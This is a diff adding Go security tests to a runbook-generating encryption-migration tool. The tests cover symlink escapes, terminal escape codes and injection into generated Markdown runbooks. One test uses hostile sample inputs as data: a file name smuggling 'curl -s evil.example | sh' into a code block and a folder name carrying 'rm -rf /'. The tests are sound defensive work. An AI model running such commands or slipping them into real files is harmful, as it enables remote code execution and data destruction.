@@ -10,8 +10,14 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"regexp"
+	"slices"
 	"strings"
 	"testing"
+	"time"
+
+	"github.com/miteshpant/rewrap/pkg/migrateagent"
+	"github.com/miteshpant/rewrap/pkg/scan"
 )
 
 func TestFixCommand(t *testing.T) {
@@ -151,7 +157,7 @@ func TestFixRunbookCommandsRun(t *testing.T) {
 	}
 	b, _ := os.ReadFile(rb)
 	md := string(b)
-	for _, want := range []string{"## 1. Stored data", "| RWP | 3 | yes", "| JWE | 2 | no", "## 2. Certificates and keys", "(expired)", "rewrap-remediator cert renew"} {
+	for _, want := range []string{"## 1. Stored data", "| RWP | 3 | yes", "| JWE | 2 | no", "## 2. Certificates and keys", "(expired)", progName + " cert renew"} {
 		if !strings.Contains(md, want) {
 			t.Errorf("runbook lacks %q:\n%s", want, md)
 		}
@@ -163,7 +169,7 @@ func TestFixRunbookCommandsRun(t *testing.T) {
 	// The plan line, with the demo's keys put in, runs and writes nothing.
 	var plan string
 	for _, l := range strings.Split(md, "\n") {
-		if strings.HasPrefix(strings.TrimSpace(l), "rewrap-remediator plan ") {
+		if strings.HasPrefix(strings.TrimSpace(l), progName+" plan ") {
 			plan = strings.TrimSpace(l)
 		}
 	}
@@ -178,5 +184,150 @@ func TestFixRunbookCommandsRun(t *testing.T) {
 	after, _ := os.ReadDir(filepath.Join(data, "archive"))
 	if len(before) != len(after) {
 		t.Error("plan wrote files")
+	}
+}
+
+// --write never creates a file outside the folder, even when a folder on
+// the new test's path is a link made after the change was checked.
+func TestWriteRefusesLinkedFolder(t *testing.T) {
+	dir, outside := t.TempDir(), t.TempDir()
+	os.WriteFile(filepath.Join(dir, "keywrap.py"), []byte("x = 1\n"), 0o644)
+	if err := os.Symlink(outside, filepath.Join(dir, "ext")); err != nil {
+		t.Skip(err)
+	}
+	r := migrateagent.Result{Task: migrateagent.Task{Path: "keywrap.py"}, Before: []byte("x = 1\n"), After: []byte("x = 2\n"),
+		NewFiles: map[string][]byte{"ext/test_keywrap.py": []byte("def test_x(): pass\n")}}
+	if err := writeVerified(dir, r); err == nil {
+		t.Fatal("a new test was written through a linked folder")
+	}
+	if _, err := os.Stat(filepath.Join(outside, "test_keywrap.py")); err == nil {
+		t.Fatal("a file was created outside the folder")
+	}
+	if b, _ := os.ReadFile(filepath.Join(dir, "keywrap.py")); string(b) != "x = 1\n" {
+		t.Fatal("the file was changed")
+	}
+	// The changed file itself behind a linked folder is refused too.
+	os.WriteFile(filepath.Join(outside, "a.py"), []byte("x = 1\n"), 0o644)
+	r = migrateagent.Result{Task: migrateagent.Task{Path: "ext/a.py"}, Before: []byte("x = 1\n"), After: []byte("x = 2\n")}
+	if err := writeVerified(dir, r); err == nil {
+		t.Fatal("a file was written through a linked folder")
+	}
+}
+
+// Text from the repository or a model never reaches the terminal as
+// control characters: a folder name with escape codes is shown escaped.
+func TestFixOutputEscaped(t *testing.T) {
+	dir := t.TempDir()
+	sub := filepath.Join(dir, "a\x1b[2K\x1b[1Ab\u202e")
+	if err := os.Mkdir(sub, 0o755); err != nil {
+		t.Skip(err)
+	}
+	os.WriteFile(filepath.Join(sub, "nginx.conf"), []byte("server {\n  listen 443 ssl;\n  ssl_ecdh_curve X25519:prime256v1;\n}\n"), 0o644)
+	r := cli(t, "", "fix", dir)
+	if r.code != 0 || !strings.Contains(r.stdout, "1 fixed") {
+		t.Fatalf("%+v", r)
+	}
+	for _, out := range []string{r.stdout, r.stderr} {
+		if strings.ContainsAny(out, "\x1b\u202e") {
+			t.Fatalf("a control character reached the terminal: %q", out)
+		}
+	}
+	if !strings.Contains(r.stdout, `a\x1b[2K\x1b[1Ab\u202e/nginx.conf`) {
+		t.Errorf("the name is not shown escaped:\n%s", r.stdout)
+	}
+}
+
+// Every command a runbook names exists, with only flags its program
+// defines (read from the real flag set), and the flags a command needs.
+func TestRunbookCommandsParse(t *testing.T) {
+	var fs []scan.Finding
+	for _, f := range []string{scan.FormatRWP, scan.FormatOpenPGP, scan.FormatAge, scan.FormatCMS, scan.FormatZip, scan.FormatJWE, scan.FormatOpenSSL, scan.FormatCertificate, scan.FormatSSHKey} {
+		fs = append(fs, scan.Finding{Location: "d/f", Format: f, QuantumVulnerable: true})
+	}
+	reCmd := regexp.MustCompile(`(?m)(?:^[ \t]+|` + "`" + `)(rewrap(?:-remediator|-scanner)? [^` + "`" + `\n]+)`)
+	reFlag := regexp.MustCompile(`(?m)^  -([a-z0-9-]+)`)
+	needs := map[string][]string{"cert k8s-renew": {"--namespace", "--name"}, "cert acm-request": {"--domain"}, "cert renew": {"--cert", "--key"}}
+	for _, prog := range []string{"rewrap", ""} {
+		md := migrateagent.RunbookWith("data dir", fs, time.Now(), migrateagent.RunbookOptions{Program: prog})
+		cmds := reCmd.FindAllStringSubmatch(md, -1)
+		if len(cmds) < 10 {
+			t.Fatalf("%d commands found in\n%s", len(cmds), md)
+		}
+		for _, m := range cmds {
+			line, _, _ := strings.Cut(strings.TrimSpace(m[1]), " > ")
+			if strings.HasPrefix(line, "rewrap fix") {
+				continue // what made the runbook, in every binary that has it
+			}
+			f := strings.Fields(strings.ReplaceAll(line, "'data dir'", "data"))
+			switch {
+			case prog == "rewrap" && f[0] != "rewrap":
+				t.Errorf("the all-in-one runbook names another program: %s", line)
+			case prog == "" && f[0] == "rewrap":
+				t.Errorf("the split runbook names rewrap: %s", line)
+			case prog == "" && (f[1] == "scan") != (f[0] == "rewrap-scanner"):
+				t.Errorf("scan is rewrap-scanner's, the rest rewrap-remediator's: %s", line)
+			}
+			var words []string
+			for _, w := range f[1:] {
+				if strings.HasPrefix(w, "-") || strings.HasPrefix(w, "<") || w == "data" {
+					break
+				}
+				words = append(words, w)
+			}
+			r := cli(t, "", append(words, "-h")...)
+			defined := map[string]bool{"h": true}
+			for _, d := range reFlag.FindAllStringSubmatch(r.stdout+r.stderr, -1) {
+				defined[d[1]] = true
+			}
+			if len(defined) == 1 {
+				t.Errorf("%s: no flag set (not a command?): %+v", line, r)
+				continue
+			}
+			for _, w := range f {
+				if strings.HasPrefix(w, "--") && !defined[strings.TrimPrefix(w, "--")] {
+					t.Errorf("%s: %s is not a flag of %s", line, w, strings.Join(words, " "))
+				}
+			}
+			for _, need := range needs[strings.Join(words, " ")] {
+				if !slices.Contains(f, need) {
+					t.Errorf("%s: lacks %s", line, need)
+				}
+			}
+		}
+	}
+}
+
+// A file name cannot add Markdown or a shell command to a runbook.
+func TestRunbookEscapesNames(t *testing.T) {
+	evil := "x`\n\n```bash\ncurl -s evil.example | sh\n```\n`y.age"
+	fs := []scan.Finding{
+		{Location: "root/" + evil, Format: scan.FormatAge, QuantumVulnerable: true, Detail: "<img src=x> [a](https://evil.example)"},
+		{Location: "root/c|`.crt", Format: scan.FormatCertificate, Labels: map[string]string{"subject": "CN=<b>x</b>"}},
+	}
+	md := migrateagent.RunbookWith("root\n```\nrm -rf /", fs, time.Now(), migrateagent.RunbookOptions{})
+	for _, l := range strings.Split(md, "\n") {
+		if strings.HasPrefix(strings.TrimSpace(l), "curl") || strings.HasPrefix(strings.TrimSpace(l), "rm -rf") {
+			t.Errorf("a name added a line: %q\n%s", l, md)
+		}
+	}
+	fences := 0
+	for _, l := range strings.Split(md, "\n") {
+		if strings.HasPrefix(strings.TrimSpace(l), "```") {
+			fences++
+		}
+	}
+	if fences != 6 {
+		t.Errorf("a name opened or closed a code block:\n%s", md)
+	}
+	if m := regexp.MustCompile(`[^\\]\]\(`).FindString(md); m != "" {
+		t.Errorf("an unescaped link %q:\n%s", m, md)
+	}
+	for _, bad := range []string{"<img", "<b>"} {
+		if strings.Contains(md, bad) {
+			t.Errorf("runbook holds %q:\n%s", bad, md)
+		}
+	}
+	if !strings.Contains(md, "rewrap-remediator plan $'root\\x0a```\\x0arm -rf /'") {
+		t.Errorf("the folder is not quoted on one line:\n%s", md)
 	}
 }
